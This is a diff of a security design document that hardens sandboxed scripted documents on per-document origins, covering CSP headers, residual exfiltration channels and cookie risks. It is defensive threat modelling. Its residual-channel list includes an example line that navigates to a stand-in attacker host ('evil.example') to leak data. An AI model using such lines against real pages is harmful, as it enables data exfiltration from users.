 <li><strong>What the isolation buys.</strong> A scripted version on <code>&lt;docid&gt;.slopcafe.tech</code>
-runs in its own unique per-document origin on a distinct registrable domain,
-with its own private <code>localStorage</code>/<code>IndexedDB</code>, no app cookies, no app DOM,
-no sibling-document storage or DOM access, no <code>fetch</code>/XHR/<code>WebSocket</code>/
-<code>EventSource</code>/<code>sendBeacon</code> under <code>connect-src 'none'</code>, no subresource loads
-from <code>&lt;docid&gt;.slopcafe.tech</code> (<code>img-src data:; font-src data:</code>), no popups/
-modals/forms in v1, and no sandbox break-out.</li>
-<li><strong>Residual exfiltration &amp; phishing channels on scripted docs.</strong>
+runs in its own unique per-document origin on a distinct registrable domain
+(<code>Origin-Agent-Cluster: ?1</code>, <code>Cross-Origin-Resource-Policy: same-origin</code>,
+<code>Permissions-Policy</code> deny-all, <code>X-DNS-Prefetch-Control: off</code>), with its own
+private <code>localStorage</code>/<code>IndexedDB</code>, no app cookies, no app DOM, no
+sibling-document storage or DOM access, no Service Workers or Web Workers,
+no <code>fetch</code>/XHR/<code>WebSocket</code>/<code>EventSource</code>/<code>sendBeacon</code> under
+<code>connect-src 'none'</code>, no subresource loads from <code>&lt;docid&gt;.slopcafe.tech</code>
+(<code>img-src data:; font-src data:</code>), no popups/modals/forms in v1, no framed
+self-navigation (blocked by <code>SHELL_CSP</code>'s exact <code>frame-src</code>), and no sandbox
+break-out.</li>
+<li><strong>Residual exfiltration, DoS &amp; phishing channels on scripted docs.</strong>
 <code>connect-src 'none'</code> does <strong>not</strong> mean "zero exfiltration":
 <ol>
+<li><em>Top-level self-navigation (<code>location = "https://evil.example/?d=…"</code>):</em>
+blocked when framed by <code>SHELL_CSP</code>'s exact <code>frame-src</code>, <strong>unblocked if
+opened top-level</strong> because <code>sandbox</code> allows self-navigation and CSP
+<code>navigate-to</code> has zero browser support. Mitigated for private docs by
+Decision #2 (framed-only via <code>Sec-Fetch-Dest: iframe</code>); remains a residual
+on any public scripted doc opened standalone (or private docs if Kyle
+chooses Decision #2's alternative).</li>
+<li><em>DNS prefetch (<code>&lt;link rel="dns-prefetch"&gt;</code>):</em> CSP <code>default-src 'none'</code>
+does not reliably block DNS prefetching across all engines; mitigated
+belt-and-suspenders by <code>X-DNS-Prefetch-Control: off</code> on content <code>/raw</code>,
+still listed as a residual channel.</li>
 <li><em>WebRTC (STUN/DNS):</em> <code>connect-src 'none'</code> does not govern WebRTC;
 <code>webrtc 'block'</code> closes it in supporting engines, leaving residual
 STUN/DNS exposure on browsers that do not enforce <code>webrtc 'block'</code>.</li>
@@ -1509,8 +2030,12 @@ above to leave the frame.</li>
 <code>slopcafe.com</code> shell; mitigated by the visible "Scripted document" shell
 marker, no popups in v1, and <code>Cross-Origin-Opener-Policy: same-origin</code> on
 app-origin HTML pages.</li>
-<li><em>Cross-doc <code>Domain=slopcafe.tech</code> cookie channel (pre-PSL):</em> documented in
-§11.1; closable later via optional PSL listing.</li>
+<li><em>Domain-wide cookie bombing &amp; cross-doc <code>Domain=slopcafe.tech</code> cookie
+channel (permanent non-PSL residual):</em> documented in §11.1; mitigated by
+operator-only scripted opt-in as a security condition and opportunistic
+<code>Clear-Site-Data: "cookies"</code> self-healing below 128 KB.</li>
+<li><em><code>public_id</code> in DNS/SNI (if reversible base32 is chosen):</em> closed by
+Decision #3's keyed one-way HMAC label.</li>
 </ol>
 </li>
 <li><strong>What it does not buy.</strong> Browser 0-days in the sandbox/CSP implementation
@@ -1539,9 +2064,11 @@ wildcard TLS, never per-project). PLATFORM-v2 remains frozen as historical
 lineage — §7.1 agrees with this plan and is cross-referenced rather than
 edited. Two concrete SOLO refinements sit on top of PLATFORM-v2 §7:
 <ol>
-<li><em>DNS-label bijection:</em> PLATFORM-v2 uses lowercase UUIDs as <code>docid</code>; SOLO's
-existing <code>public_id</code> is case-sensitive 22-char base64url, so SOLO encodes
-it losslessly to a 27-char lowercase base32 label (<code>[a-z2-7]{27}</code>, §4.1).</li>
+<li><em>DNS-label encoding:</em> PLATFORM-v2 uses lowercase UUIDs as <code>docid</code>; SOLO's
+existing <code>public_id</code> is case-sensitive 22-char base64url, so SOLO maps it
+to a lowercase base32 label — either a keyed one-way 26-char HMAC label
+(recommended in Decision #3 so <code>public_id</code> does not leak in DNS/SNI) or a
+reversible 27-char base32 bijection (§4.1).</li>
 <li><em>Scripted sandbox (<code>allow-same-origin</code>):</em> PLATFORM-v2 §7.2's Phase-2 draft
 omitted <code>allow-same-origin</code> (forcing opaque origins with no <code>localStorage</code>).
 SOLO intentionally grants <code>sandbox="allow-scripts allow-same-origin"</code> on
@@ -1566,13 +2093,14 @@ remaining choices before implementation slices begin.)</em></p>
 (<code>sanitize_scripted</code> — <code>&lt;script&gt;</code> rules, interactive form/canvas/dialog tags,
 keeping <code>on*=</code> stripped) is the companion design that this one unblocks.</li>
 <li><strong>Per-version profile shape &amp; opt-in authority.</strong> Storing the profile on
-<code>versions</code> (<code>versions.script_profile</code>, recommended in §9) and gating scripted
-writes as operator-only in v1 (recommended in open decision #3) — confirm
-alongside the authoring design.</li>
-<li><strong>Public Suffix List (PSL) listing for <code>slopcafe.tech</code>.</strong> Optional post-v1
-hardening to prevent sibling <code>Domain=slopcafe.tech</code> cookie tossing (§11.1);
-not required for v1 due to the ≥2-year registration requirement, scale
-criteria, and slow propagation.</li>
+<code>versions</code> (<code>versions.script_profile</code>, recommended in §9) and keeping
+scripted writes <strong>operator-only as a required security condition</strong> while
+<code>slopcafe.tech</code> is off the PSL (Decisions #1 and #7) — confirm alongside the
+authoring design.</li>
+<li><strong>Public Suffix List (PSL) listing for <code>slopcafe.tech</code> (not a realistic fix
+for SOLO).</strong> PSL Private submissions require ≥2 years remaining registration
+and PSL guidelines decline small projects not serving thousands of users
+(§11.1); only revisit if Slopcafe ever reaches multi-tenant scale.</li>
 <li><strong>Token TTL / re-mint UX.</strong> If long-lived open shells with stale iframes
 (or standalone private tabs hitting the ~5 min TTL) prove annoying, a tiny
 same-origin re-mint endpoint (app origin, cookie-gated) could refresh the
